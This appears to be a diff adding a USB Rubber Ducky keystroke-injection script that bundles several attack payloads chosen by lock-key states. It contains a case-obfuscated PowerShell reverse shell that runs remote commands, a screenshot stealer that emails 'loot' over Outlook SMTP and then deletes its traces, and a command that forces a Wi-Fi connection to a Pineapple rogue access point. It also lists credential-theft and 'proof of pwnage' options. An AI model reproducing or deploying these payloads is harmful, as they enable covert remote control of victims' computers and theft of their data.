@@ -1,0 +1,63 @@
+DEFINE VID VID_D34D
+DEFINE PID PID_B33F
+DEFINE MAN MAN_Pentest
+DEFINE PROD PROD_DUCKY
+DEFINE SERIAL SERIAL_30062049
+DEFINE CLEANUP FALSE
+DEFINE LHOST 8.8.8.8
+DEFINE LPORT 69
+DEFINE BEACON icanhazip.com
+DEFINE OUTLOOK_USER user@outlook.com
+DEFINE OUTLOOK_PASS Password1!
+DEFINE CRAB_DELAY_SEC 60
+DEFINE CRAB_DURATION_MIN 10
+DEFINE PINEAPPLE_SSID PineApple
+IF ($_OS == NOT_WINDOWS) THEN
+IF ($_CAPSLOCK_ON == TRUE ) THEN
+IF ($_SCROLLLOCK_ON == TRUE ) THEN
+IF ($_NUMLOCK_ON == TRUE ) THEN
+STRING $l = (
+STRING 'Choose payload -> Press one -> Press two -> Repeat',
+STRING 'P0 [-][-][-] : This window.',
+STRING 'P1 [-][-][N] : Network info.',
+STRING 'P2 [-][S][-] : Proof of Pwnage.',
+STRING 'P3 [-][S][N] : User credentials.',
+STRING 'P4 [C][-][-] : Reverse shell.',
+STRING 'P5 [C][-][N] : Ducky_crab.',
+STRING 'P6 [C][S][-] : Connect2pinapple.',
+STRING 'P7 [C][S][N] : Storage.')
+DELAY 666
+STRING $c=nEw-oBjECt SYstEm.NEt.SOcKEts.TCPClIEnt("
+STRING LHOST
+STRING ",
+STRING LPORT
+STRING  );$s=$c.GetSTreAm();[byte[]]$b=0..65535|%{0};whILe(($i=$s.REad($b,0,$b.LeNgTh))-ne 0){;$d=(NEw-OBjeCT -TYpeNamE sYsTeM.TeXt.ASCIIEncoding).GetStRIng($b,0,$i);$z=(ieX $d 2>&1|oUt-STriNG);$x=$z+"Ducky@PS "+(pwd)+"> ";$y=([text.encoding]::ASCII).GEtByTEs($x);$s.WrIte($y,0,$y.LEnGTh);$s.FlUSh()};$c.CloSE();exit
+STRING $f="Home.xml";
+STRING $SSID="
+STRING PINEAPPLE_SSID
+STRING ";
+STRING $SSIDHEX=($SSID.ToCharArray() |foreach-object {'{0:X}' -f ([int]$_)}) -join'';
+STRING $xmlfile="<?xml version=""1.0""?><WLANProfile xmlns=""http://www.microsoft.com/networking/WLAN/profile/v1""><name>$SSID</name><SSIDConfig><SSID><hex>$SSIDHEX</hex><name>$SSID</name></SSID></SSIDConfig><connectionType>ESS</connectionType><connectionMode>manual</connectionMode><MSM><security><authEncryption><authentication>open</authentication><encryption>none</encryption><useOneX>false</useOneX></authEncryption></security></MSM></WLANProfile>";$XMLFILE > ($f);netsh wlan add profile filename="$($f)";netsh wlan connect name=$SSID;exit
+STRING "`$t = new-timespan -Minutes
+STRING CRAB_DURATION_MIN
+STRING " | Out-File Pictures\screens.ps1 -Append
+STRING "Send-MailMessage -From
+STRING  OUTLOOK_USER
+STRING  -To
+STRING  -Subject `"Screenshot loot`" -Body `"Please find attached your screenshot update`" -Attachment `"Pictures\Screens\`$fn`" -SmtpServer smtp-mail.outlook.com -Port 587 -UseSsl -Credential (New-Object -TypeName System.Management.Automation.PSCredential -ArgumentList
+STRING , (ConvertTo-SecureString -String `"
+STRING OUTLOOK_PASS
+STRING `" -AsPlainText -Force))" | Out-File Pictures\screens.ps1 -Append
+STRING "start-sleep -seconds
+STRING CRAB_DELAY_SEC
+STRING  `n} `nSet-ExecutionPolicy -ExecutionPolicy Undefined -Scope CurrentUser `nGet-ChildItem Pictures\Screens -Include *.* -Recurse | ForEach {`$_.Delete()} `nRemove-Item Pictures\screens -Confirm:`$false `nRemove-Item Pictures\screens.ps1 -Force `nexit" | Out-File Pictures\screens.ps1 -Append
+IF ($_BUTTON_PUSH_RECEIVED == TRUE ) THEN
+IF (($_CAPSLOCK_ON == FALSE) && (($_NUMLOCK_ON == FALSE) && ($_SCROLLLOCK_ON == FALSE))) THEN
+ELSE IF (($_CAPSLOCK_ON == FALSE) && (($_NUMLOCK_ON == FALSE) && ($_SCROLLLOCK_ON == TRUE))) THEN
+ELSE IF (($_CAPSLOCK_ON == FALSE) && (($_NUMLOCK_ON == TRUE) && ($_SCROLLLOCK_ON == FALSE))) THEN
+ELSE IF (($_CAPSLOCK_ON == FALSE) && (($_NUMLOCK_ON == TRUE) && ($_SCROLLLOCK_ON == TRUE))) THEN
+ELSE IF (($_CAPSLOCK_ON == TRUE) && (($_NUMLOCK_ON == FALSE) && ($_SCROLLLOCK_ON == FALSE))) THEN
+ELSE IF (($_CAPSLOCK_ON == TRUE) && (($_NUMLOCK_ON == FALSE) && ($_SCROLLLOCK_ON == TRUE))) THEN
+ELSE IF (($_CAPSLOCK_ON == TRUE) && (($_NUMLOCK_ON == TRUE) && ($_SCROLLLOCK_ON == FALSE))) THEN
+ELSE IF (($_CAPSLOCK_ON == TRUE) && (($_NUMLOCK_ON == TRUE) && ($_SCROLLLOCK_ON == TRUE))) THEN
+IF (CLEANUP == TRUE) THEN
